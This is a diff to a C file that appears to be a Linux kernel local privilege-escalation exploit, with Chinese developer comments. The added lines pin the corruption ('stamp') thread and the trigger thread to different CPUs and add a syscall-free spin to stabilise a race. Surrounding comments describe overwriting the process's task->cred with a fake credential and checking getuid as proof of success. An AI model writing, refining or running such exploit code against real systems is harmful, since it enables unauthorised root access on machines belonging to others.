@@ -2845,6 +2845,7 @@ static void stamp_waiter(void)
               char _b2[96]; snprintf(_b2, sizeof _b2, "ssm-join r=%d errno=%d ifi=%u", _js, errno, *(uint32_t *)(buf + 0x00)); mark(_b2); }
         }
     }
+    if (getenv("G12_PIN_CPU")) pin_cpu(1);   /* ★A583: 盖章线程独占 CPU1（此处仍是盖章之前的 syscall） */
     { int _on = MCAST_BLOCK_SOURCE;
       const char *_oe = getenv("G12_MCAST_OPT");
       if (_oe && _oe[0]) _on = (int)strtol(_oe, NULL, 0);
@@ -2957,12 +2958,16 @@ static volatile int g_w_spin_go, g_w_spin_done;
  * 动机：A579 实测链在写之后挂死，若由 main 触发，main 永远回不到用户态 ⇒ getuid 取证跑不到。
  * 由 trig 线程触发后，main 只需等一小会儿就能读自己的 cred（我们已把 main 的 task->cred 改成假 cred）。 */
 static volatile int g_trig_go;
+/* ★A583: 官方缓解 —— 盖章线程与触发线程绑到不同 CPU，且盖章后只做用户态自旋 */
+
 static void *trig_thread_fn(void *arg)
 {
     struct { unsigned int size, policy; unsigned long long flags; int nice;
              unsigned int priority; unsigned long long rt, dl, period; } sa;
     (void)arg;
+    if (getenv("G12_PIN_CPU")) pin_cpu(0);          /* 触发器放 CPU0 */
     while (!g_trig_go) __asm__ __volatile__("yield" ::: "memory");
+    while (!g_w_stamped) __asm__ __volatile__("yield" ::: "memory");   /* 紧自旋，无 syscall */
     memset(&sa, 0, sizeof sa);
     sa.size = (unsigned int)sizeof sa; sa.policy = 3;
     sa.nice = getenv("G12_WALK_NICE") ? atoi(getenv("G12_WALK_NICE")) : 19;
